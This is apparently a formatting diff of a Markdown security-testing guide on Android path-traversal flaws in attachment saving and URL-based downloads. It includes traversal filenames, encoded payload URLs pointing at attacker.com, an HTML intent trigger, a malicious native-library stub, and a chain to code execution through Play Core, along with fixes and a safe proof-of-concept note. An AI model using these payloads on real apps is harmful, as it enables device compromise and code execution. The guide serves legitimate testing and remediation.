@@ -15,11 +15,13 @@ Two patterns:
 ## Indicators of Vulnerability
 
 **V1:**
+
 - App saves attachments using server/sender filename appended to fixed base
 - No stripping of `/`, `\`, `..` from filename
 - No canonicalization confirming path within base
 
 **V2:**
+
 - Exported activity/receiver accepts `android.intent.action.VIEW` with `http://`/`https://`
 - Download/save calls `Uri.getLastPathSegment()` for filename
 - No sanitization of `../`, `%2F`, `%5C` before path construction
@@ -36,6 +38,7 @@ Two patterns:
 4. Traversal resolves write outside intended dir
 
 **Malicious filenames:**
+
 ```
 ../../../PathTraversal/code.txt
 ../../../../data/local/tmp/payload.sh
@@ -51,7 +54,7 @@ If app normalizes client-side, use Caido to inject traversal in filename field.
 ### Exploitation Targets
 
 | Target Path | Impact |
-|------------|--------|
+| ------------ | -------- |
 | `/storage/emulated/0/<custom>/` | Arbitrary dirs/files in shared storage |
 | `../../../Android/data/<package>/` | Overwrite app-private if scoped storage not enforced |
 | `../../DCIM/Camera/` | Plant fake images/media |
@@ -72,6 +75,7 @@ If app normalizes client-side, use Caido to inject traversal in filename field.
 `getLastPathSegment()` returns final component after URL-decoding. For `https://attacker.com/x/..%2F..%2Ffile.pdf` → returns `../../file.pdf`. App using directly as filename → `%2F` bypasses raw-URL checks.
 
 **Vulnerable pattern:**
+
 ```xml
 <intent-filter>
     <action android:name="android.intent.action.VIEW"/>
@@ -87,6 +91,7 @@ File savePath = new File(downloadsDir, filename); // traversal occurs here
 ```
 
 Deeper traversal → app private data:
+
 ```
 https://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F<package>%2Ffiles%2Fsplitcompat%2F<id>%2Fnative-libraries%2F<ModuleName>.config.arm64_v8a%2Flibopencv_info.so
 ```
@@ -94,6 +99,7 @@ https://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F<package>%
 ### Escalating to RCE via Play Core
 
 Apps using Play Core load native libs from:
+
 ```
 /data/data/<package>/files/splitcompat/<id>/native-libraries/<FeatureModule>.config.arm64_v8a/
 ```
@@ -101,6 +107,7 @@ Apps using Play Core load native libs from:
 **Chain:** URL traversal writes malicious `.so` → trigger feature → module loads → RCE.
 
 **HTML trigger:**
+
 ```html
 <script>
 window.location.href="intent://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fdata%2Fdata%2F<target.package>%2Ffiles%2Fsplitcompat%2F<module-id>%2Fnative-libraries%2F<FeatureModule>.config.arm64_v8a%2Flibopencv_info.so#Intent;scheme=http;type=application/*;package=<target.package>;component=<target.package>/.<TargetActivity>;end";
@@ -108,6 +115,7 @@ window.location.href="intent://attacker.com/x/x/x/x/x/..%2F..%2F..%2F..%2F..%2Fd
 ```
 
 **Malicious `.so`:**
+
 ```c
 JNIEXPORT jint JNI_OnLoad(JavaVM* vm, void* reserved) {
     if (fork() == 0) {
@@ -118,6 +126,7 @@ JNIEXPORT jint JNI_OnLoad(JavaVM* vm, void* reserved) {
 ```
 
 **Fix:**
+
 ```java
 private static final String FILE_NAME_RESERVED_CHARACTER = "[*/\\\\|?<>\"]";
 String rawName = fileURI.getLastPathSegment();
@@ -145,6 +154,7 @@ Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short
 
 1. `Uri.getLastPathSegment()` URL-decodes — `%2F` → `/`. Not safe for path construction.
 2. Canonicalize + bound-check:
+
    ```java
    File base = new File(Environment.getExternalStoragePublicDirectory(
        Environment.DIRECTORY_DOWNLOADS).getAbsolutePath());
@@ -153,6 +163,7 @@ Safe PoC: write innocuous marker to `splitcompat/`, confirm presence, stop short
        throw new SecurityException("Path traversal detected");
    }
    ```
+
 3. Apps using `splitcompat/` for native lib delivery = security-sensitive escalation surface.
 4. Scoped storage (Android 10+) limits V1, not V2 (targets private `files/`).
 5. Exported activities accepting arbitrary URLs = attack surface. Intent-accessible download flows warrant traversal testing.
